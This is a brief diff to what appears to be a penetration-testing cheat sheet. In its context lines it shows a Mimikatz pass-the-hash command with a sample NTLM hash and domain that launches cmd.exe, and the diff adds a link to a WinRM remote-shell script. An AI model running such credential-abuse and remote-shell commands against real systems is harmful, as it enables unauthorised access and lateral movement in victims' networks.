@@ -38,3 +38,8 @@
 
 ###  PTH -> web 
 `privilege::debug sekurlsa::pth /user:pth /ntlm:57f5f9f45e6783753407ae3a8b13b032 /domain:TEST /run:cmd.exe   `
+
+
+
+### WINRM Shell
+https://github.com/Alamot/code-snippets/blob/master/winrm/winrm_shell.rb
